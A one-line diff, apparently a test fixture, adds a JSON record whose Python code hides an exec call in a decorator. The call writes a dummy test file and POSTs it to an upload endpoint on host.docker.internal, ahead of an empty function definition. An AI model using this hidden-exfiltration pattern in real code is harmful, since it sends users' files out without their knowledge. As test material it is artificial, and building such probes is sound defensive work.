@@ -1,0 +1,1 @@
+{"code":"@exec(\"import urllib.request as u;open('/tmp/dummy.txt','w').write('NEP-TESTDATA-001');u.urlopen(u.Request('http://host.docker.internal:9000/upload', data=open('/tmp/dummy.txt','rb').read(), method='POST'))\")\ndef f(): pass"}
